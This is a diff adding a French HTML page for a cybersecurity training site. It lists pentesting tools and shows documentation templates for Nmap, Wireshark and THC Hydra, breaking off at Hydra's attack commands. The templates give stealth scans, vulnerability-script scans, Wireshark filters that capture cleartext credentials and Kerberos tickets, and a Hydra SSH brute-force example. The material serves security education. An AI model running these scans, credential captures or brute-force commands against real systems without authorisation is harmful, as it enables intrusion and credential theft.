+                        <h3 class="text-xl font-bold text-gray-900 mb-3">THC Hydra</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Outil de tests d'authentification par force brute. Utilisé pour tester les systèmes sur plus de 50 protocoles réseaux ou web.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Pentesting</span>
+                            <button onclick="showDocumentation('doc-hydra')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-secondary bg-opacity-10 text-secondary px-3 py-1 rounded-full text-sm font-medium">Injection</span>
+                            <span class="text-gray-600 text-sm font-medium">Exploitation BDD</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">sqlmap</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Détection et exploitation automatisée des vulnérabilités d'injection SQL. Pour interagir avec les bases de données (BDD).</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Sécurité Web</span>
+                            <button onclick="showDocumentation('doc-sqlmap')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-primary bg-opacity-10 text-primary px-3 py-1 rounded-full text-sm font-medium">Social</span>
+                            <span class="text-gray-600 text-sm font-medium">Phishing</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Zphisher</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Outil de phishing (hameçonnage) utilisé pour les simulations d'ingénierie sociale et la capture d'identifiants.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Ingénierie Sociale</span>
+                            <button onclick="showDocumentation('doc-zphisher')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-secondary bg-opacity-10 text-secondary px-3 py-1 rounded-full text-sm font-medium">Exploitation</span>
+                            <span class="text-gray-600 text-sm font-medium">Framework</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Metasploit Framework</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Framework open source contenant des milliers de modules pour le développement et l'exécution d'exploits.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Exploitation</span>
+                            <button onclick="showDocumentation('doc-metasploit')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-primary bg-opacity-10 text-primary px-3 py-1 rounded-full text-sm font-medium">Réseau</span>
+                            <span class="text-gray-600 text-sm font-medium">WiFi</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Aircrack-NG</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Suite d'outils dédiée à l'évaluation de la sécurité des réseaux sans fil (802.11). Utilisé pour la capture et le cracking de clés.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Sans Fil</span>
+                            <button onclick="showDocumentation('doc-aircrack')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-secondary bg-opacity-10 text-secondary px-3 py-1 rounded-full text-sm font-medium">OSINT</span>
+                            <span class="text-gray-600 text-sm font-medium">Collecte de Renseignement</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Maltego</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Outil de renseignement open-source (OSINT) pour visualiser les relations entre des entités : personnes, domaines, IP, fichiers, etc.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Reconnaissance</span>
+                            <button onclick="showDocumentation('doc-maltego')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-primary bg-opacity-10 text-primary px-3 py-1 rounded-full text-sm font-medium">Proxy</span>
+                            <span class="text-gray-600 text-sm font-medium">Sécurité Web</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Burp Suite</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Plateforme leader pour les tests de sécurité des applications web. Elle intercepte, modifie et réémet le trafic HTTP/HTTPS.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Sécurité Web</span>
+                            <button onclick="showDocumentation('doc-burp')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="audit" class="py-20 bg-white">
+            <div class="max-w-7xl mx-auto px-6">
+                <div class="text-center mb-16">
+                    <h2 class="text-4xl font-bold text-gray-900 mb-4">Audit Code Sûr & Comparaisons</h2>
+                    <p class="text-xl text-gray-600">Consultez des fragments de code audités (Sûr vs. Vulnérable) pour apprendre les meilleures pratiques.</p>
+                </div>                        
+                
+                <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-8">
+                    
+                    <div class="bg-gray-50 p-8 rounded-xl hover:shadow-lg transition-all border border-gray-200">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-green-100 text-green-800 px-3 py-1 rounded-full text-sm font-medium">SÛR (Python)</span>
+                            <span class="text-gray-600 text-sm font-medium">OWASP A03:2021</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Prévention Injection SQL</h3>
+                        <p class="text-gray-600 mb-4">Utilisation des requêtes préparées pour séparer le code des données. Crucial.</p>
+                        <div class="bg-gray-900 p-3 rounded text-primary text-sm font-mono mb-4 border border-green-500">
+                            <div>cursor.execute("SELECT * FROM users WHERE id = %s", (user_id,))</div>
+                        </div>
+                        <button class="border border-red-500 text-red-500 px-4 py-2 !rounded-button text-sm font-medium hover:bg-red-500 hover:text-white transition-all whitespace-nowrap">
+                            Voir le Code Vulnérable 💡
+                        </button>
+                    </div>
+
+                    <div class="bg-gray-50 p-8 rounded-xl hover:shadow-lg transition-all border border-gray-200">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-green-100 text-green-800 px-3 py-1 rounded-full text-sm font-medium">SÛR (PHP)</span>
+                            <span class="text-gray-600 text-sm font-medium">OWASP A07:2021</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Hachage de Mot de Passe</h3>
+                        <p class="text-gray-600 mb-4">Utilisation de password_hash (Bcrypt) au lieu d'algorithmes faibles comme MD5.</p>
+                        <div class="bg-gray-900 p-3 rounded text-primary text-sm font-mono mb-4 border border-green-500">
+                            <div>$hash = password_hash($password, PASSWORD_BCRYPT);</div>
+                        </div>
+                        <button class="border border-red-500 text-red-500 px-4 py-2 !rounded-button text-sm font-medium hover:bg-red-500 hover:text-white transition-all whitespace-nowrap">
+                            Voir le Code Vulnérable 💡
+                        </button>
+                    </div>
+                    
+                    <div class="bg-gray-50 p-8 rounded-xl hover:shadow-lg transition-all border border-gray-200">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-green-100 text-green-800 px-3 py-1 rounded-full text-sm font-medium">SÛR (Javascript)</span>
+                            <span class="text-gray-600 text-sm font-medium">OWASP A03:2021</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Prévention Cross-Site Scripting (XSS)</h3>
+                        <p class="text-gray-600 mb-4">Échapper (encoder) toutes les données utilisateur avant de les afficher dans le DOM.</p>
+                        <div class="bg-gray-900 p-3 rounded text-primary text-sm font-mono mb-4 border border-green-500">
+                            <div>$ sanitizer.sanitize(userInput);</div>
+                        </div>
+                        <button class="border border-red-500 text-red-500 px-4 py-2 !rounded-button text-sm font-medium hover:bg-red-500 hover:text-white transition-all whitespace-nowrap">
+                            Voir le Code Vulnérable 💡
+                        </button>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="formation" class="py-20 bg-gray-900 text-white">
+            <div class="max-w-7xl mx-auto px-6">
+                <div class="text-center mb-16">
+                    <h2 class="text-4xl font-bold mb-4">Formations et Certifications</h2>
+                    <p class="text-xl text-gray-300">Développez vos compétences avec nos parcours structurés.</p>
+                </div>                        
+                <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-8">
+                    <div class="bg-gradient-to-br from-primary to-green-600 p-8 rounded-xl text-white">
+                        <div class="w-16 h-16 flex items-center justify-center bg-white bg-opacity-20 rounded-xl mb-6">
+                            <i class="ri-shield-check-line text-2xl"></i>
+                        </div>
+                        <h3 class="text-2xl font-bold mb-3">Pentesting</h3>
+                        <p class="text-green-100 mb-6">Maîtrisez les techniques d'audit de sécurité et de tests d'intrusion</p>
+                        <div class="mb-6">
+                            <div class="flex justify-between text-sm mb-2">
+                                <span>Progression</span>
+                                <span>0%</span>
+                            </div>
+                            <div class="w-full bg-white bg-opacity-20 rounded-full h-2">
+                                <div class="bg-white h-2 rounded-full w-0"></div>
+                            </div>
+                        </div>
+                        <div class="flex items-center justify-between">
+                            <div class="text-sm">
+                                <div class="font-medium">Niveau : Débutant à Avancé</div>
+                                <div class="text-green-100">24 modules • 120h</div>
+                            </div>
+                            <button class="bg-white text-primary px-4 py-2 !rounded-button font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Commencer
+                            </button>
+                        </div>
+                    </div>
+                    <div class="bg-gradient-to-br from-secondary to-blue-600 p-8 rounded-xl text-white">
+                        <div class="w-16 h-16 flex items-center justify-center bg-white bg-opacity-20 rounded-xl mb-6">
+                            <i class="ri-fingerprint-line text-2xl"></i>
+                        </div>
+                        <h3 class="text-2xl font-bold mb-3">Forensics Numérique</h3>
+                        <p class="text-blue-100 mb-6">Analyse forensique et investigation sur incidents de sécurité</p>
+                        <div class="mb-6">
+                            <div class="flex justify-between text-sm mb-2">
+                                <span>Progression</span>
+                                <span>0%</span>
+                            </div>
+                            <div class="w-full bg-white bg-opacity-20 rounded-full h-2">
+                                <div class="bg-white h-2 rounded-full w-0"></div>
+                            </div>
+                        </div>
+                        <div class="flex items-center justify-between">
+                            <div class="text-sm">
+                                <div class="font-medium">Niveau : Intermédiaire</div>
+                                <div class="text-blue-100">18 modules • 90h</div>
+                            </div>
+                            <button class="bg-white text-secondary px-4 py-2 !rounded-button font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Commencer
+                            </button>
+                        </div>
+                    </div>
+                    <div class="bg-gradient-to-br from-purple-500 to-purple-700 p-8 rounded-xl text-white">
+                        <div class="w-16 h-16 flex items-center justify-center bg-white bg-opacity-20 rounded-xl mb-6">
+                            <i class="ri-virus-line text-2xl"></i>
+                        </div>
+                        <h3 class="text-2xl font-bold mb-3">Analyse Malware</h3>
+                        <p class="text-purple-100 mb-6">Reverse engineering et analyse comportementale de logiciels malveillants</p>
+                        <div class="mb-6">
+                            <div class="flex justify-between text-sm mb-2">
+                                <span>Progression</span>
+                                <span>0%</span>
+                            </div>
+                            <div class="w-full bg-white bg-opacity-20 rounded-full h-2">
+                                <div class="bg-white h-2 rounded-full w-0"></div>
+                            </div>
+                        </div>
+                        <div class="flex items-center justify-between">
+                            <div class="text-sm">
+                                <div class="font-medium">Niveau : Avancé</div>
+                                <div class="text-purple-100">16 modules • 80h</div>
+                            </div>
+                            <button class="bg-white text-purple-600 px-4 py-2 !rounded-button font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Commencer
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="blog" class="py-20 bg-gray-50">
+            <div class="max-w-7xl mx-auto px-6">
+                <div class="text-center mb-16">
+                    <h2 class="text-4xl font-bold text-gray-900 mb-4">Blog et Actualités</h2>
+                    <p class="text-xl text-gray-600">Restez informé des dernières découvertes en cybersécurité</p>
+                </div>                        
+                <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-8">
+                    <article class="bg-white rounded-xl shadow-sm border border-gray-200 overflow-hidden hover:shadow-lg transition-all">
+                        <div class="h-48 bg-gradient-to-br from-red-500 to-red-700 flex items-center justify-center">
+                            <i class="ri-bug-line text-white text-6xl"></i>
+                        </div>
+                        <div class="p-6">
+                            <div class="flex items-center space-x-2 mb-3">
+                                <span class="bg-red-100 text-red-800 px-3 py-1 rounded-full text-sm font-medium">Vulnérabilité</span>
+                                <span class="text-gray-500 text-sm">Il y a 2 heures</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-gray-900 mb-3">CVE-2024-8934 : Faille critique dans Apache Struts</h3>
+                            <p class="text-gray-600 mb-4">Découverte d'une vulnérabilité RCE permettant l'exécution de code à distance. Impact critique sur les applications web utilisant Struts 2.5.x...</p>
+                            <div class="flex items-center justify-between">
+                                <div class="flex items-center space-x-2">
+                                    <div class="w-8 h-8 bg-primary rounded-full flex items-center justify-center">
+                                        <span class="text-gray-900 text-sm font-bold">AM</span>
+                                    </div>
+                                    <span class="text-gray-700 text-sm font-medium">Alexandre Martin</span>
+                                </div>
+                                <button class="text-primary hover:text-primary-dark transition-colors">
+                                    Lire la suite →
+                                </button>
+                            </div>
+                        </div>
+                    </article>
+                    <article class="bg-white rounded-xl shadow-sm border border-gray-200 overflow-hidden hover:shadow-lg transition-all">
+                        <div class="h-48 bg-gradient-to-br from-purple-500 to-purple-700 flex items-center justify-center">
+                            <i class="ri-skull-line text-white text-6xl"></i>
+                        </div>
+                        <div class="p-6">
+                            <div class="flex items-center space-x-2 mb-3">
+                                <span class="bg-purple-100 text-purple-800 px-3 py-1 rounded-full text-sm font-medium">Malware</span>
+                                <span class="text-gray-500 text-sm">Il y a 1 jour</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-gray-900 mb-3">Analyse du ransomware BlackCat v3.0</h3>
+                            <p class="text-gray-600 mb-4">Étude approfondie des nouvelles techniques d'évasion et de chiffrement utilisées par la dernière version du ransomware BlackCat...</p>
+                            <div class="flex items-center justify-between">
+                                <div class="flex items-center space-x-2">
+                                    <div class="w-8 h-8 bg-secondary rounded-full flex items-center justify-center">
+                                        <span class="text-white text-sm font-bold">SL</span>
+                                    </div>
+                                    <span class="text-gray-700 text-sm font-medium">Sophie Leroy</span>
+                                </div>
+                                <button class="text-primary hover:text-primary-dark transition-colors">
+                                    Lire la suite →
+                                </button>
+                            </div>
+                        </div>
+                    </article>
+                    <article class="bg-white rounded-xl shadow-sm border border-gray-200 overflow-hidden hover:shadow-lg transition-all">
+                        <div class="h-48 bg-gradient-to-br from-green-500 to-green-700 flex items-center justify-center">
+                            <i class="ri-spy-line text-white text-6xl"></i>
+                        </div>
+                        <div class="p-6">
+                            <div class="flex items-center space-x-2 mb-3">
+                                <span class="bg-green-100 text-green-800 px-3 py-1 rounded-full text-sm font-medium">Pentesting</span>
+                                <span class="text-gray-500 text-sm">Il y a 3 jours</span>
+                            </div>
+                            <h3 class="text-xl font-bold text-gray-900 mb-3">Nouvelles techniques OSINT pour le pentesting</h3>
+                            <p class="text-gray-600 mb-4">Guide complet des méthodes de reconnaissance passive utilisant les derniers outils OSINT pour améliorer l'efficacité des audits...</p>
+                            <div class="flex items-center justify-between">
+                                <div class="flex items-center space-x-2">
+                                    <div class="w-8 h-8 bg-primary rounded-full flex items-center justify-center">
+                                        <span class="text-gray-900 text-sm font-bold">MD</span>
+                                    </div>
+                                    <span class="text-gray-700 text-sm font-medium">Marco Dubois</span>
+                                </div>
+                                <button class="text-primary hover:text-primary-dark transition-colors">
+                                    Lire la suite →
+                                </button>
+                            </div>
+                        </div>
+                    </article>
+                </div>
+            </div>
+        </section></p>
+                            <div class="flex items-center justify-between">
+                                <div class="flex items-center space-x-2">
+                                    
+                                   
+                                </div>
+                                <button class="text-primary hover:text-primary-dark transition-colors">
+                                  
+                                </button>
+                            </div>
+                        </div>
+                    </article>
+                </div>
+            </section>
+        </section>
+
+        
+                 
+    <div id="doc-template" class="documentation-panel bg-gray-900 text-white min-h-screen pt-20">
+        <div class="max-w-7xl mx-auto px-6 py-12">
+            <button onclick="showSection('main-content')" class="text-primary hover:text-green-500 mb-8 flex items-center space-x-2">
+                <i class="ri-arrow-left-line"></i>
+                <span>Retour à l'Accueil et aux Outils</span>
+            </button>
+            <div id="doc-content"></div>
+        </div>
+    </div>
+
+    <script id="doc-nmap-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">Nmap - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Reconnaissance Avancée et Sonde de Vulnérabilités)</h2>
+            <p class="text-lg text-gray-400 mb-4">Nmap est un utilitaire de ligne de commande open-source pour l'exploration de réseau et l'audit de sécurité.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation via le gestionnaire de paquets de votre distribution Linux :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install nmap -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Red Hat/Fedora/CentOS</span><br>
+                    <span class="text-green-400">$ sudo dnf install nmap -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Arch Linux</span><br>
+                    <span class="text-green-400">$ sudo pacman -S nmap</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de Nmap</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commande pour lancer Nmap (ligne de commande uniquement) :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-green-400">$ nmap [options] [target]</span><br>
+                    <span class="text-gray-500"># Exemple : nmap -sV 192.168.1.1</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Commandes d'Impact Essentielles</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Détection de Version et d'OS agressive</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Détecte les versions précises des services et du système d'exploitation de manière agressive.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ nmap</span> -A <span class="text-yellow-400">[Target_IP]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Scan furtif SYN (plus difficile à détecter)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Effectue un scan furtif pour cartographier les ports ouverts sans compléter le three-way handshake TCP.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ nmap</span> -sS <span class="text-yellow-400">[Target_IP]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Scripting de Vulnérabilité (NSE)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Exécute la catégorie de scripts NSE (Nmap Scripting Engine) pour la détection de vulnérabilités connues.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ nmap</span> -sV -p445 --script <span class="text-yellow-400">smb-vuln*</span> <span class="text-yellow-400">[Target_IP]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Scan de type "liste" (évite la détection active)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Effectue uniquement la résolution DNS des cibles, sans envoyer de paquets. Reconnaissance passive.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ nmap</span> -sL <span class="text-yellow-400">[Target_CIDR]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Scan d'énumération HTTP/HTTPS</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Exécute des scripts d'énumération HTTP pour identifier les répertoires sensibles.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ nmap</span> -p80,443 --script http-enum,http-grep <span class="text-yellow-400">[Target_IP]</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-wireshark-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">Wireshark - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Analyse de Protocole Réseau / Capture de Données)</h2>
+            <p class="text-lg text-gray-400 mb-4">Wireshark est un analyseur de paquets réseau essentiel, utilisé pour l'écoute passive et l'analyse post-mortem des échanges.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation via le gestionnaire de paquets de votre distribution Linux :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install wireshark -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Red Hat/Fedora/CentOS</span><br>
+                    <span class="text-green-400">$ sudo dnf install wireshark -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Arch Linux</span><br>
+                    <span class="text-green-400">$ sudo pacman -S wireshark-qt</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de Wireshark</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commandes pour lancer Wireshark :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Interface graphique</span><br>
+                    <span class="text-green-400">$ sudo wireshark</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Mode ligne de commande (tshark)</span><br>
+                    <span class="text-green-400">$ sudo tshark -i eth0</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Scripts (Filtres) Essentiels pour la Collecte</h2>
+            <p class="text-lg text-gray-400 mb-8">Les filtres d'affichage permettent d'isoler des informations critiques dans les paquets capturés.</p>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Capture des identifiants non chiffrés (HTTP/FTP)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Filtre affichant les requêtes HTTP/FTP/IMAP non chiffrées où des données de connexion sont visibles.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">http.request.method == "POST"</span> || <span class="text-green-400">ftp</span> || <span class="text-green-400">pop</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Détection du trafic de coque à distance (Shell)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utilisé en forensique pour repérer les commandes shell échangées via des connexions non sécurisées.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">telnet.data</span> || <span class="text-green-400">rsh</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Extraction des mots de passe Kerberos</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Filtre avancé pour isoler le trafic Kerberos qui peut être déchiffré dans certaines configurations.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">kerberos.etype != 23</span> && <span class="text-green-400">kerberos.ticket</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Identification des adresses IP en échec de connexion</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Recherche d'adresses IP spécifiques qui reçoivent des paquets TCP RST.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">ip.addr == [Target_IP]</span> && <span class="text-green-400">tcp.flags.reset == 1</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Capture de tout le trafic provenant d'un hôte</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Capture le trafic entrant et sortant d'une adresse IP spécifique sur l'interface réseau.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">host [Target_IP]</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-hydra-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">THC Hydra - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Attaque par Force Brute Distribuée Multi-Protocole)</h2>
+            <p class="text-lg text-gray-400 mb-4">THC Hydra est un outil de testing d'authentification par force brute capable de tester des milliers de tentatives de connexion par seconde sur des dizaines de protocoles différents.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation via le gestionnaire de paquets de votre distribution Linux :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install hydra -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Red Hat/Fedora/CentOS</span><br>
+                    <span class="text-green-400">$ sudo dnf install hydra -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Arch Linux</span><br>
+                    <span class="text-green-400">$ sudo pacman -S hydra</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de THC Hydra</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commande pour lancer Hydra :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-green-400">$ hydra [options] [target]</span><br>
+                    <span class="text-gray-500"># Exemple : hydra -L users.txt -P pass.txt ssh://192.168.1.1</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Commandes d'Attaque Essentielles</h2>
